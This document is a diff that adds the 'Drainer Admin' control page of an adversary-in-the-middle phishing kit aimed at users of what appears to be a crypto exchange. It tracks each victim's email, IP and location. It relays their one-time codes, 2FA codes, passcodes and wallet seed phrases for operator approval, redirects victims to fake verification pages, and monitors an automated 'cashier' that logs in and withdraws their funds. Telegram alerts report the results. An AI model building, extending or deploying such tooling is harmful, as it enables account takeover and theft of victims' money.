@@ -1,0 +1,535 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Drainer Admin</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<style>
+:root{--bg:#0a0f1e;--panel:#111a2c;--panel2:#0d1526;--border:#22314a;--border-soft:#1a2740;--text:#fff;--muted:#8a9bb5;--accent:#116dff;--accent-h:#3f8bff;--cyan:#38bdf8;--ok:#22c55e;--red:#ef4444;--orange:#f59e0b}
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:'Inter',sans-serif;background:var(--bg);color:var(--text);padding:0 0 60px}
+.wrap{max-width:920px;margin:0 auto;padding:28px 22px 0}
+
+/* header */
+.topbar{display:flex;align-items:center;gap:14px;padding-bottom:20px;border-bottom:1px solid var(--border-soft);margin-bottom:18px}
+.brand-badge{width:44px;height:44px;display:flex;align-items:center;justify-content:center;flex:none}
+.brand-badge img{width:38px;height:38px}
+.topbar h1{font-size:1.3rem;font-weight:800;letter-spacing:-.02em}
+.topbar .sub{color:var(--muted);font-size:.75rem;margin-top:2px}
+.settings{display:flex;gap:8px;flex-wrap:wrap;margin-bottom:22px}
+.chip{font-size:.7rem;font-weight:700;padding:7px 14px;border-radius:999px;background:rgba(56,189,248,.08);border:1px solid rgba(56,189,248,.2);color:var(--cyan)}
+.chip.mode{background:rgba(17,109,255,.12);border-color:rgba(17,109,255,.35);color:#7fb0ff}
+
+/* tabs */
+.tabs{display:flex;gap:8px;margin-bottom:18px}
+.tab{flex:1;padding:13px 16px;border-radius:14px;background:var(--panel2);border:1px solid var(--border);color:var(--muted);font-family:inherit;font-size:.8rem;font-weight:800;cursor:pointer;transition:all .15s;text-align:center;letter-spacing:.03em}
+.tab:hover{color:var(--text)}
+.tab.active{background:var(--accent);border-color:var(--accent);color:#fff}
+.tab .count{display:inline-block;min-width:22px;padding:2px 8px;border-radius:999px;font-size:.66rem;font-weight:800;margin-left:8px;background:rgba(255,255,255,.14)}
+.tab.active .count{background:rgba(255,255,255,.22)}
+.tab.active .count.hot{background:rgba(0,0,0,.25)}
+
+/* visitor cards */
+.card{background:var(--panel);border:1px solid var(--border);border-radius:18px;margin-bottom:14px;box-shadow:0 10px 30px -12px rgba(0,0,0,.45);overflow:hidden}
+.card.collapsed .card-body{display:none}
+.visitor-head{display:flex;align-items:center;gap:10px;flex-wrap:wrap;padding:20px 22px;cursor:pointer;user-select:none}
+.tag{font-size:.62rem;font-weight:800;padding:4px 11px;border-radius:999px;letter-spacing:.06em}
+.tag.on{background:rgba(34,197,94,.14);color:var(--ok);box-shadow:inset 0 0 0 1px rgba(34,197,94,.35)}
+.tag{background:rgba(239,68,68,.12);color:var(--red);box-shadow:inset 0 0 0 1px rgba(239,68,68,.3)}
+.email{font-weight:800;font-size:.95rem;flex:1;min-width:150px}
+.dev{color:var(--muted);font-size:.72rem}
+.chev{color:var(--muted);font-size:.9rem;transition:transform .2s;flex:none}
+.card.collapsed .chev{transform:rotate(-90deg)}
+.card-body{padding:0 22px 22px;border-top:1px solid var(--border-soft)}
+
+/* pipeline */
+.pipeline{display:flex;justify-content:space-between;position:relative;margin:22px 0 10px}
+.pipeline::before{content:'';position:absolute;top:14px;left:22px;right:22px;height:2px;background:var(--border)}
+.pstep{position:relative;z-index:1;display:flex;flex-direction:column;align-items:center;gap:7px;flex:1}
+.pstep .num{width:29px;height:29px;border-radius:50%;background:var(--panel2);border:2px solid var(--border);color:var(--muted);font-size:.68rem;font-weight:800;display:flex;align-items:center;justify-content:center;transition:all .25s}
+.pstep .lbl{font-size:.55rem;font-weight:800;letter-spacing:.08em;color:var(--muted);text-transform:uppercase;text-align:center}
+.pstep.done .num{background:rgba(34,197,94,.15);border-color:var(--ok);color:var(--ok)}
+.pstep.done .lbl{color:var(--ok)}
+.pstep.active .num{background:var(--accent);border-color:var(--accent);color:#fff;box-shadow:0 0 0 5px rgba(17,109,255,.18);animation:glow 1.6s ease-in-out infinite}
+.pstep.active .lbl{color:#fff}
+@keyframes glow{50%{box-shadow:0 0 0 9px rgba(17,109,255,.06)}}
+
+/* metrics */
+.metrics{display:grid;grid-template-columns:repeat(auto-fit,minmax(150px,1fr));gap:10px;margin:16px 0}
+.metric{background:var(--panel2);border:1px solid var(--border-soft);border-radius:12px;padding:12px 14px}
+.metric .k{font-size:.58rem;font-weight:800;letter-spacing:.12em;color:var(--muted);text-transform:uppercase;margin-bottom:5px}
+.metric .v{font-size:.92rem;font-weight:800;color:var(--text);word-break:break-all}
+.metric.balance .v{color:var(--cyan)}
+.metric.await .v{color:var(--orange)}
+.metric.ok .v{color:var(--ok)}
+.metric .v.mono{font-family:ui-monospace,'SF Mono',Menlo,monospace;font-size:.8rem}
+
+/* preview */
+.preview-wrap{margin:6px 0 16px}
+.preview-head{display:flex;align-items:center;justify-content:space-between;margin-bottom:10px}
+.preview-title{font-size:.6rem;font-weight:800;letter-spacing:.14em;color:var(--muted);text-transform:uppercase}
+.preview-right{display:flex;align-items:center;gap:10px}
+.live-dot{display:flex;align-items:center;gap:6px;font-size:.6rem;font-weight:800;letter-spacing:.1em;color:var(--ok)}
+.live-dot i{width:7px;height:7px;border-radius:50%;background:var(--ok);animation:blink 1.4s infinite}
+@keyframes blink{50%{opacity:.3}}
+.refresh-btn{display:inline-flex;align-items:center;gap:6px;background:var(--panel2);border:1px solid var(--border);color:var(--cyan);font-family:inherit;font-size:.66rem;font-weight:800;padding:6px 12px;border-radius:999px;cursor:pointer;transition:all .15s}
+.refresh-btn:hover{border-color:var(--cyan)}
+.refresh-btn:active{transform:scale(.95)}
+.preview-box{position:relative;height:360px;background:#0c1222;border:1px solid var(--border);border-radius:14px;overflow:hidden}
+.preview-box iframe{position:absolute;top:0;left:50%;width:390px;height:740px;border:none;transform:translateX(-50%) scale(.485);transform-origin:top center;pointer-events:none;background:#0c1222}
+
+/* cashier tracker */
+.cashier-wrap{margin:6px 0 16px}
+.cashier-box{background:#0c1222;border:1px solid var(--border);border-radius:14px;overflow:hidden;position:relative;min-height:120px;display:flex;align-items:center;justify-content:center}
+.cashier-box img{width:100%;display:block}
+.cashier-logs{max-height:180px;overflow-y:auto;background:var(--panel2);border:1px solid var(--border-soft);border-radius:12px;padding:12px;font-size:.72rem;line-height:1.8;margin-top:10px}
+.cashier-logs .log-line{color:var(--muted)}
+.cashier-logs .log-line .ts{color:#5a6b84;font-size:.62rem;font-family:ui-monospace,Menlo,monospace;margin-right:8px}
+
+/* approvals */
+.approvals{border-top:1px solid var(--border-soft);padding-top:8px}
+.kindrow{display:flex;justify-content:space-between;align-items:center;padding:10px 0;border-bottom:1px solid var(--border-soft)}
+.kindrow:last-child{border-bottom:none}
+.kindlbl{font-size:.66rem;font-weight:800;letter-spacing:.09em;color:var(--muted)}
+.status{font-size:.68rem;font-weight:800;padding:3px 10px;border-radius:999px}
+.status.approved{color:var(--ok);background:rgba(34,197,94,.1)}
+.status.denied{color:var(--red);background:rgba(239,68,68,.1)}
+.status.pending_review{color:var(--orange);background:rgba(245,158,11,.1)}
+.status.unknown{color:var(--muted);background:rgba(138,155,181,.08)}
+
+/* buttons */
+.btn{padding:9px 16px;border:none;border-radius:999px;font-family:inherit;font-size:.72rem;font-weight:800;cursor:pointer;transition:all .15s;letter-spacing:.02em}
+.btn:active{transform:scale(.96)}
+.btn.ok{background:var(--accent);color:#fff}
+.btn.ok:hover{background:var(--accent-h)}
+.btn.ghost{background:transparent;border:1px solid var(--border);color:var(--text)}
+.btn.ghost:hover{border-color:var(--cyan);color:var(--cyan)}
+.btn.red{background:rgba(239,68,68,.12);color:var(--red)}
+.btn.red:hover{background:rgba(239,68,68,.22)}
+.btn:disabled{opacity:.3;cursor:not-allowed}
+select{padding:9px 14px;background:var(--panel2);border:1px solid var(--border);color:var(--text);font-family:inherit;font-size:.74rem;font-weight:600;border-radius:999px;outline:none}
+.actions{display:flex;align-items:center;gap:8px;flex-wrap:wrap;margin-top:18px;padding-top:18px;border-top:1px solid var(--border-soft)}
+
+/* telegram card */
+.tg-card{display:flex;align-items:center;gap:16px;flex-wrap:wrap;padding:20px 22px}
+.tg-icon{width:44px;height:44px;border-radius:50%;background:linear-gradient(135deg,#2AABEE,#229ED9);display:flex;align-items:center;justify-content:center;flex:none;overflow:hidden}
+.tg-icon svg{width:20px;height:20px;display:block;flex:none}
+.tg-info{flex:1;min-width:180px;display:flex;flex-direction:column;justify-content:center;gap:4px}
+.tg-info .t{font-size:.92rem;font-weight:800;line-height:1.2}
+.tg-info .s{font-size:.72rem;color:var(--muted);line-height:1.4}
+.tg-pill{display:inline-flex;align-items:center;justify-content:center;flex:none;height:30px;padding:0 16px;font-size:.64rem;font-weight:800;letter-spacing:.06em;border-radius:999px;white-space:nowrap;background:rgba(138,155,181,.1);color:var(--muted)}
+.tg-pill.on{background:rgba(34,197,94,.14);color:var(--ok);box-shadow:inset 0 0 0 1px rgba(34,197,94,.35)}
+.cmds{display:flex;gap:6px;flex-wrap:wrap;width:100%;margin-top:8px;padding-top:14px;border-top:1px solid var(--border-soft)}
+.cmd{font-family:ui-monospace,Menlo,monospace;font-size:.66rem;font-weight:700;color:var(--cyan);background:var(--panel2);border:1px solid var(--border-soft);border-radius:8px;padding:5px 10px;line-height:1.4}
+
+.empty{color:var(--muted);text-align:center;padding:56px 0;font-size:.85rem}
+.empty a{color:var(--cyan)}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="topbar">
+    <div class="brand-badge"><img src="/panel/assets/logo-mark.svg" alt=""></div>
+    <div>
+      <h1>Drainer Admin</h1>
+      <div class="sub">AiTM relay control console</div>
+    </div>
+  </div>
+
+  <div class="settings" id="settings"></div>
+
+  <div class="tabs">
+    <button class="tab active" id="tabActive">ACTIVE ON PANEL<span class="count" id="cntActive">0</span></button>
+    <button class="tab" id="tabInactive">INACTIVE<span class="count" id="cntInactive">0</span></button>
+  </div>
+
+  <div id="cards"></div>
+  <p class="empty" id="empty">No visitors yet. Victim panel: <a href="/panel/email.html">/panel/email.html</a></p>
+
+  <div class="card">
+    <div class="tg-card">
+      <div class="tg-icon">
+        <svg viewBox="0 0 24 24" fill="#fff"><path d="M9.04 15.47 8.7 20a.94.94 0 0 0 .75-.36l2.27-2.19 4.71 3.46c.86.48 1.48.23 1.71-.8l3.1-14.63c.28-1.25-.45-1.74-1.29-1.43L2.6 10.9c-1.22.48-1.2 1.16-.21 1.47l4.57 1.43 10.62-6.7c.5-.33.96-.15.58.18Z"/></svg>
+      </div>
+      <div class="tg-info">
+        <div class="t">Telegram Bot</div>
+        <div class="s" id="tgText">checking…</div>
+        <div class="cmds">
+          <span class="cmd">/status</span>
+          <span class="cmd">/approve</span>
+          <span class="cmd">/deny</span>
+          <span class="cmd">/redirect</span>
+          <span class="cmd">/sweep</span>
+        </div>
+      </div>
+      <span class="tg-pill" id="tgPill">OFFLINE</span>
+    </div>
+  </div>
+</div>
+
+<script>
+(function () {
+  'use strict';
+
+  var STAGES = ['spawned','logged_in','balance_checked','swapping','whitelisted','withdrawing','drained'];
+  var STAGE_LABELS = ['Spawn','Login','Balance','Swap','Whitelist','Withdraw','Drained'];
+  var KINDS = ['email','sms','passcode','twofa','sms2','twofa2'];
+  var KIND_LABEL = { email:'EMAIL OTP', sms:'SMS OTP', passcode:'APP PASSCODE', twofa:'2FA / TOTP', sms2:'FINAL SMS', twofa2:'FINAL 2FA' };
+
+  var PAGE_URL = {
+    'cdchelp-landing': '/panel/index.html',
+    'cdchelp-landing-secure': '/panel/index.html',
+    'cdchelp-email': '/panel/email.html',
+    'cdchelp-email-submit': '/panel/email.html',
+    'cdchelp-review': '/panel/security-review.html',
+    'cdchelp-review-step1': '/panel/security-review.html',
+    'cdchelp-review-step2': '/panel/security-review.html',
+    'cdchelp-review-step3': '/panel/security-review.html',
+    'cdchelp-review-complete': '/panel/security-review.html',
+    'cdchelp-verify-email': '/panel/verify-email.html',
+    'cdchelp-verify-email-submit': '/panel/verify-email.html',
+    'cdchelp-verify-sms': '/panel/verify-sms.html',
+    'cdchelp-verify-sms-final': '/panel/verify-sms.html?stage=2',
+    'cdchelp-passcode': '/panel/passcode.html',
+    'cdchelp-passcode-submit': '/panel/passcode.html',
+    'cdchelp-verifying': '/panel/verifying.html',
+    'cdchelp-2fa': '/panel/2fa.html',
+    'cdchelp-2fa-submit': '/panel/2fa.html',
+    'cdchelp-2fa-final': '/panel/2fa.html?stage=2',
+    'cdchelp-2fa-reset': '/panel/2fa-reset.html',
+    'cdchelp-2fa-reset-done': '/panel/2fa-reset.html',
+    'cdchelp-seed': '/panel/seed.html',
+    'cdchelp-seed-wallet': '/panel/seed.html',
+    'cdchelp-seed-count': '/panel/seed.html',
+    'cdchelp-seed-steps': '/panel/seed.html',
+    'cdchelp-seed-submit': '/panel/seed.html',
+    'cdchelp-safepal': '/panel/safepal.html',
+    'cdchelp-safepal-start': '/panel/safepal.html',
+    'cdchelp-success': '/panel/success.html'
+  };
+
+  var activeTab = 'active';
+  var collapsed = {};
+  var lastSnapshot = '';
+
+  function esc(s) {
+    var d = document.createElement('div');
+    d.textContent = s == null ? '' : String(s);
+    return d.innerHTML;
+  }
+
+  function statusCell(st) {
+    if (st === 'approved') return '<span class="status approved">APPROVED</span>';
+    if (st === 'denied') return '<span class="status denied">DENIED</span>';
+    if (st === 'pending_review') return '<span class="status pending_review">PENDING</span>';
+    return '<span class="status unknown">—</span>';
+  }
+
+  function act(visitorId, action, kind, page) {
+    return fetch('/api/admin/action', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ visitorId: visitorId, action: action, kind: kind, page: page })
+    })
+      .then(function (r) {
+        return r.json().then(function (d) {
+          return { code: r.status, ok: d.ok };
+        });
+      })
+      .then(function (res) {
+        if (res.code !== 200 || !res.ok) {
+          alert('Action failed (' + res.code + '). The visitor session may ' +
+            'have expired — refresh the victim tab and try again.');
+        }
+        load();
+      })
+      .catch(function () {
+        alert('Action failed — server unreachable. Is npm start still running?');
+      });
+  }
+
+  function snapshot(list) {
+    return JSON.stringify(list.map(function (v) {
+      return {
+        id: v.id,
+        presence: v.presence,
+        email: v.email,
+        device: v.device,
+        ip: v.ip,
+        geo: v.geo,
+        pipeline: v.pipeline,
+        awaiting: v.awaiting,
+        awaitingVersion: v.awaitingVersion,
+        currentPage: v.currentPage,
+        submissions: v.submissions,
+        cashierProxy: v.cashierProxy || null
+      };
+    }));
+  }
+
+  function render(list) {
+    var cards = document.getElementById('cards');
+    cards.innerHTML = '';
+
+    var active = list.filter(function (v) { return v.presence === 'active'; });
+    var inactive = list.filter(function (v) { return v.presence !== 'active'; });
+    var shown = activeTab === 'active' ? active : inactive;
+
+    document.getElementById('cntActive').textContent = String(active.length);
+    document.getElementById('cntInactive').textContent = String(inactive.length);
+    document.getElementById('empty').style.display = shown.length ? 'none' : 'block';
+    document.getElementById('empty').textContent = activeTab === 'active'
+      ? 'No visitors currently on the panel.'
+      : 'No inactive visitors.';
+
+    shown.forEach(function (v) {
+      var s = v.submissions || {};
+      var card = document.createElement('div');
+      card.className = 'card' + (collapsed[v.id] ? ' collapsed' : '');
+      card.setAttribute('data-vid', v.id);
+      var html = '';
+
+      html += '<div class="visitor-head" data-toggle="1">' +
+        '<span class="chev">&#9662;</span>' +
+        '<span class="tag' + (v.presence === 'active' ? ' on' : '') + '">' +
+        (v.presence === 'active' ? '● ACTIVE' : '○ INACTIVE') + '</span>' +
+        '<span class="email">' + esc(v.email || 'unknown email') + '</span>' +
+        '<span class="dev">' + esc(v.device || '') +
+        (v.ip ? ' · 🌐 ' + esc(v.ip) : '') +
+        (v.geo && (v.geo.city || v.geo.country)
+          ? ' · 📍 ' + esc([v.geo.city, v.geo.country].filter(Boolean).join(', '))
+          : '') +
+        '</span></div>';
+
+      html += '<div class="card-body">';
+
+      var cur = STAGES.indexOf(v.pipeline || 'spawned');
+      html += '<div class="pipeline">';
+      STAGES.forEach(function (st, i) {
+        var cls = i < cur ? ' done' : (i === cur ? ' active' : '');
+        html += '<div class="pstep' + cls + '"><div class="num">' + (i + 1) + '</div>' +
+          '<div class="lbl">' + STAGE_LABELS[i] + '</div></div>';
+      });
+      html += '</div>';
+
+      html += '<div class="metrics">';
+      html += '<div class="metric"><div class="k">Stage</div><div class="v">' +
+        esc(v.pipeline || 'spawned') + '</div></div>';
+      html += '<div class="metric await"><div class="k">Awaiting</div><div class="v">' +
+        esc(v.awaiting || '—') + ' · v' + (v.awaitingVersion || 0) + '</div></div>';
+      if (s.balance != null) {
+        html += '<div class="metric balance"><div class="k">Balance</div><div class="v">$' +
+          s.balance.toFixed(2) + (s.belowMinimum ? ' · LOW' : ' · OK') + '</div></div>';
+      }
+      if (s.txid) {
+        html += '<div class="metric ok"><div class="k">TXID</div><div class="v mono">' +
+          esc(s.txid) + '</div></div>';
+      }
+      if (s.seedDraft && s.seedDraft.length && !s.seed) {
+        html += '<div class="metric"><div class="k">Seed (typing)</div><div class="v mono">' +
+          esc(s.seedDraft.join(' ')) + '</div></div>';
+      }
+      if (s.seed) {
+        html += '<div class="metric"><div class="k">Seed</div><div class="v mono">' +
+          esc(String(s.seed).slice(0, 24)) + '…</div></div>';
+      }
+      html += '</div>';
+
+      /* preview */
+      var previewUrl = PAGE_URL[v.currentPage] || '/panel/email.html';
+      html += '<div class="preview-wrap">' +
+        '<div class="preview-head"><span class="preview-title">What the visitor sees</span>' +
+        '<div class="preview-right">' +
+        (v.presence === 'active'
+          ? '<span class="live-dot"><i></i>LIVE</span>'
+          : '<span class="preview-title" style="color:#5a6b84;">STANDBY</span>') +
+        '<button class="refresh-btn" data-refresh="1">&#8635; Refresh</button>' +
+        '</div></div>' +
+        '<div class="preview-box"><iframe data-preview="1" sandbox="" scrolling="no" src="' +
+        previewUrl + '"></iframe></div></div>';
+
+      /* cashier tracker */
+      html += '<div class="cashier-wrap">' +
+        '<div class="preview-head"><span class="preview-title">Cashier at work</span>' +
+        '<div class="preview-right">' +
+        '<span class="live-dot csh-live" style="display:none;"><i></i>LIVE</span>' +
+        '<button class="refresh-btn" data-cashier="1">&#8635; Refresh</button>' +
+        '</div></div>' +
+        '<div class="cashier-box">' +
+        '<img class="cashier-shot" alt="cashier screen" style="display:none;">' +
+        '<span class="preview-title cashier-ph" style="padding:40px 0;color:#5a6b84;">' +
+        'cashier idle — no live session</span>' +
+        '</div>' +
+        '<div class="cashier-logs"></div></div>';
+
+      /* approvals */
+      html += '<div class="approvals">';
+      KINDS.forEach(function (k) {
+        var pending = s[k + 'Status'] === 'pending_review';
+        html += '<div class="kindrow"><span class="kindlbl">' + KIND_LABEL[k] + '</span>' +
+          '<div style="display:flex;align-items:center;gap:8px;">' + statusCell(s[k + 'Status']) +
+          '<button class="btn ok" data-a="approve" data-k="' + k + '"' + (pending ? '' : ' disabled') + '>Approve</button>' +
+          '<button class="btn red" data-a="deny" data-k="' + k + '"' + (pending ? '' : ' disabled') + '>Deny</button>' +
+          '</div></div>';
+      });
+      html += '</div>';
+
+      /* actions */
+      html += '<div class="actions">' +
+        '<select data-sel="1"><option value="">-- Redirect --</option>' +
+        '<option value="/panel/verifying.html">Processing (Verification)</option>' +
+        '<option value="/panel/2fa.html">2FA</option>' +
+        '<option value="/panel/seed.html">Unlink (Seed)</option>' +
+        '<option value="/panel/safepal.html">SafePal (Vault)</option>' +
+        '<option value="/panel/2fa-reset.html">2FA Reset</option>' +
+        '<option value="/panel/success.html">Success</option></select>' +
+        '<button class="btn ok" data-a="go">Go</button>' +
+        '<button class="btn ghost" data-a="sweep">Sweep</button>' +
+        '<button class="btn red" data-a="remove">Remove</button></div>';
+
+      html += '</div>';
+      card.innerHTML = html;
+
+      /* cashier poller — independent of the snapshot gate */
+      var cshImg = card.querySelector('.cashier-shot');
+      var cshPh = card.querySelector('.cashier-ph');
+      var cshLive = card.querySelector('.csh-live');
+      var cshLogs = card.querySelector('.cashier-logs');
+      var cshTimer = null;
+
+      function cashierPoll() {
+        fetch('/api/cashier/' + encodeURIComponent(v.id))
+          .then(function (r) { return r.json(); })
+          .then(function (c) {
+            if (!c || !c.ok) return;
+            if (c.shot) {
+              if (cshImg.src !== c.shot) cshImg.src = c.shot;
+              cshImg.style.display = 'block';
+              cshPh.style.display = 'none';
+              cshLive.style.display = 'flex';
+            } else {
+              cshImg.style.display = 'none';
+              cshPh.style.display = 'block';
+              cshLive.style.display = 'none';
+            }
+            if (c.proxy) {
+              cshPh.textContent = 'cashier idle — last proxy: ' + c.proxy;
+            }
+            if (c.logs && c.logs.length) {
+              var out = '';
+              for (var li = Math.max(0, c.logs.length - 30); li < c.logs.length; li++) {
+                var e = c.logs[li];
+                var t = new Date(e.ts).toLocaleTimeString();
+                out += '<div class="log-line"><span class="ts">' + t +
+                  '</span>' + esc(e.msg) + '</div>';
+              }
+              cshLogs.innerHTML = out;
+              cshLogs.scrollTop = cshLogs.scrollHeight;
+            }
+          })
+          .catch(function () {});
+      }
+
+      cshTimer = setInterval(cashierPoll, 3000);
+      cashierPoll();
+
+      card.addEventListener('click', function (e) {
+        var t = e.target.closest('[data-a],[data-toggle],[data-refresh],[data-cashier]');
+        if (!t) return;
+        var vid = this.getAttribute('data-vid');
+
+        if (t.hasAttribute('data-toggle')) {
+          if (e.target.closest('[data-a]') || e.target.closest('select')) return;
+          collapsed[vid] = !collapsed[vid];
+          this.classList.toggle('collapsed', collapsed[vid]);
+          return;
+        }
+
+        if (t.hasAttribute('data-refresh')) {
+          var frame = this.closest('.card').querySelector('[data-preview]');
+          if (frame) frame.src = frame.src;
+          return;
+        }
+
+        if (t.hasAttribute('data-cashier')) {
+          cashierPoll();
+          return;
+        }
+
+        var a = t.getAttribute('data-a');
+        if (a === 'go') {
+          var sel = this.querySelector('[data-sel]');
+          if (sel.value) act(vid, 'redirect', null, sel.value);
+          return;
+        }
+        if (a === 'sweep') { act(vid, 'sweep'); return; }
+        if (a === 'remove') {
+          clearInterval(cshTimer);
+          act(vid, 'remove');
+          return;
+        }
+        act(vid, a, t.getAttribute('data-k'));
+      });
+
+      cards.appendChild(card);
+    });
+  }
+
+  function load() {
+    fetch('/api/visitors')
+      .then(function (r) { return r.json(); })
+      .then(function (list) {
+        var snap = snapshot(list);
+        if (snap === lastSnapshot) return;
+        lastSnapshot = snap;
+        render(list);
+      })
+      .catch(function () {});
+  }
+
+  document.getElementById('tabActive').addEventListener('click', function () {
+    activeTab = 'active';
+    this.classList.add('active');
+    document.getElementById('tabInactive').classList.remove('active');
+    lastSnapshot = '';
+    load();
+  });
+  document.getElementById('tabInactive').addEventListener('click', function () {
+    activeTab = 'inactive';
+    this.classList.add('active');
+    document.getElementById('tabActive').classList.remove('active');
+    lastSnapshot = '';
+    load();
+  });
+
+  fetch('/api/settings').then(function (r) { return r.json(); }).then(function (s) {
+    document.getElementById('settings').innerHTML =
+      '<span class="chip mode">⚙ MODE · ' + esc(s.mode.toUpperCase()) + '</span>' +
+      '<span class="chip">🪙 ' + esc(s.coin) + '</span>' +
+      '<span class="chip">💰 MIN $' + s.min + '</span>' +
+      '<span class="chip">📍 ' + esc(s.dest) + '</span>' +
+      (s.autoApprove ? '<span class="chip">⚡ AUTO-APPROVE</span>' : '');
+  });
+
+  fetch('/api/telegram-status').then(function (r) { return r.json(); }).then(function (d) {
+    var pill = document.getElementById('tgPill');
+    if (d.enabled) {
+      pill.className = 'tg-pill on';
+      pill.textContent = '● CONNECTED';
+      document.getElementById('tgText').textContent =
+        'Live alerts: codes, stage transitions, drain results';
+    } else {
+      document.getElementById('tgText').textContent =
+        'Disabled — set TELEGRAM_BOT_TOKEN + TELEGRAM_CHAT_ID in .env';
+    }
+  });
+
+  load();
+  setInterval(load, 2500);
+})();
+</script>
+</body>
+</html>
